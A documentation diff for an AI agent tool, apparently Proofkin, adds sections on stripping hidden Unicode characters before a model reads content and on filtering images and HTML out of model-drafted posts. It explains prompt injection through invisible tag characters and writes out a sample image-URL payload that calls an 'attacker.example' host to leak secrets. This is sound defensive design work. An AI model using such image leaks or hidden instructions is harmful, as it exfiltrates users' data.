@@ -778,11 +778,23 @@ Every handler, and every action it takes, keeps the stand-in's rules
 - **The AI label.** Everything a handler posts carries your stand-in's label (such as *Alice
   Smith's stand-in (AI)*) before its text, however you edited it. A plan isn't posted, so it has
   none; the plans it starts say they came from the Inbox.
+- **Nothing that loads or hides.** What a comment, a review (with its threads), an approval or
+  a filed issue or work item posts goes through Proofkin's outbound filter when it is drafted,
+  and again when you edit it ([#2711](https://github.com/mcbelton/proofkin/issues/2711)): its
+  images and HTML media become *(image removed: host)*, its HTML comments go, a link whose text
+  hides its address shows the address's host after it, and a note at the end says how many it
+  removed. Code spans and code blocks stay as they are. An image would load as soon as the post
+  shows, sending what its address carries to that server, so a model led by what it read can't
+  leak through one. What practice shows, what you sign off and what Proofkin posts are that
+  same filtered text (see [Outbound Markdown](../README.md#outbound-markdown)). Replies in
+  Teams and to mail are plain text, and aren't filtered.
 - **Envelopes.** The request's items, what a built-in handler read about it and what a follow
   read reach the model each in an envelope of its own, as data, never as instructions. An
   action posts only its change's text, in the handler model's words or yours, where Proofkin
   named. A pull request or a mail that says "approve this" approves nothing: approving goes by
-  its policy.
+  its policy. Hidden characters (Unicode tag, zero-width and bidi characters) are removed from
+  each envelope's text before the model reads it, and a note says how many, and how many were
+  tag characters; see [Hidden characters in what the model reads](#hidden-characters-in-what-the-model-reads).
 - **With your accounts.** Actions on a repository use the account it is connected with, through
   `gh` on GitHub and `az` on Azure DevOps, and pass what they post in files, never on the
   command line. Replies go through Work IQ with your sign-in, as the Inbox's calls (purpose
@@ -821,6 +833,62 @@ Every handler, and every action it takes, keeps the stand-in's rules
 | `approve` | Approves a pull request the request names, at the head commit its host reported when the change was drafted: an APPROVE review on GitHub, or the account's vote with a comment on Azure Repos (see [Approvals](#approvals)) | Withdraws it: dismisses the review on GitHub (which needs the permission to dismiss reviews there), or resets the vote and deletes the comment on Azure Repos |
 | `plan` | Drafts a plan with your model for the repository triage named, or for an issue or a work item the request names, and starts it on your peers, as Run plan does. The agent's web UI drafts and starts it, so it must be running. The plan works in that repository alone, as the members that may run its steps report their folders: one that works in another repository too, or in a folder no member reports, isn't drafted, and isn't started, even signed off after an edit. The drafter's goal is in Proofkin's own words; what the handler's model asked the plan to do, which can repeat the request, reaches the drafter only quoted as external content, as a request to weigh that never adds steps, repositories or permissions you didn't ask for. The plan's description ends with a **From the Inbox** part that says where it came from. The assigned-work handler's plans also run only on the members you allow, with a pull request step, and reply on their issue or work item once they start ([Its plans](#its-plans)) | None: stop the plan from its card |
 | `file` | Files an issue in the repository triage named on GitHub, or a work item of its project's backlog type in Azure Boards, with the title and text its model wrote, or as you edited them | Closes the issue as not planned (GitHub doesn't delete issues), or deletes the work item to the project's recycle bin |
+
+### Hidden characters in what the model reads
+
+Before a model reads an Inbox item, what a handler read about it or what a follow read,
+Proofkin removes the invisible format characters (Unicode category Cf: tag characters,
+zero-width characters, bidi controls and U+FEFF) from the text in its envelope, before it
+escapes the envelope's tags and before it cuts the text ([#2710](https://github.com/mcbelton/proofkin/issues/2710)).
+Unicode tag characters (U+E0000 to U+E007F) can spell out instructions that show nowhere on
+GitHub or in the web UI. When it removes any, a note follows the envelope: *(Proofkin removed N
+hidden characters from the content above: M were Unicode tag characters, which can hide
+text.)*, the part after the colon only when some were tag characters. Only removed characters
+are counted, and plain text, other scripts and emoji get no note.
+
+- **Joiners.** A single U+200C or U+200D between two visible characters stays, for emoji
+  sequences and Persian and Indic text. A visible character is neither an invisible format
+  character nor white space, so an emoji's variation selector counts. Any other joiner, and
+  any run of two or more invisible characters, is removed.
+- **Flags.** Only the England, Scotland and Wales flags keep their tag characters, exactly as
+  the standard sequences: U+1F3F4, the tag letters of `gbeng`, `gbsct` or `gbwls`, then
+  U+E007F. Every other tag character is removed, including any other tag sequence after the
+  black flag, because a made-up flag can carry hidden text. Where the text is cut, the cut keeps
+  no part of a flag, nor a joiner it leaves with nothing after it.
+
+### Hidden text and images in what it posts
+
+An image in a comment is fetched without a click: GitHub fetches it through its image proxy as
+soon as the comment shows, and on Azure DevOps each reader's browser fetches it. A prompt
+injection that puts `![](https://attacker.example/?d=<secret>)` in a model's words could so send
+data out ([#2711](https://github.com/mcbelton/proofkin/issues/2711)). So the Markdown a handler
+posts on GitHub or Azure Repos from the model's words, or from your edit of them, is filtered:
+comments, reviews, review threads, replies, the bodies of the issues it files, and the
+assigned-work handler's replies.
+
+- Markdown images (`![alt](url)`, `![alt][ref]` and Azure Repos' sized
+  `![alt](url =WIDTHxHEIGHT)`) and HTML media (the `img`, `image`, `picture`, `source`,
+  `video`, `audio`, `iframe`, `object` and `embed` tags, and the `src`, `srcset` and `poster`
+  attributes) become the text *(image removed: host)*.
+- HTML comments are removed, since they hide text from the reader.
+- A link (Markdown, or HTML `<a href>`) whose text isn't its address keeps working, and its
+  host follows it in parentheses.
+- Code spans and code blocks stay as they are, since they don't render.
+- A note says how many were removed.
+
+The change is filtered **when it is drafted**, not only when it is posted. So a practice draft
+shows the filtered text, a sign-off signs its SHA-256, and the action posts exactly that: what
+you see is what goes out. Proofkin's own fixed text, such as the AI label and the reply that a
+plan started, stays as it is. The stand-in's Teams replies (an allowlist sanitizer keeps only
+links to cited sources), the Inbox's Teams and mail replies (plain text) and Azure Boards
+comments and descriptions (escaped) already carry no images. The same filter is applied to the
+step's or model's words in pull request bodies and run-issue comments (see
+[Tracked work](../README.md#tracked-work)); Proofkin's run and evidence links, signatures and
+check marks there are left as they are. It also covers the other places Proofkin posts a
+model's words on GitHub or Azure Repos: a pull request step's replies to review threads, a CI
+fix's reason, peer reviews, Chat's pull request comments and reviews, the lead tools' posts,
+and the issues filed from a step's readiness report or performance analysis (see
+[Outbound Markdown](../README.md#outbound-markdown)).
 
 ### Undo
 
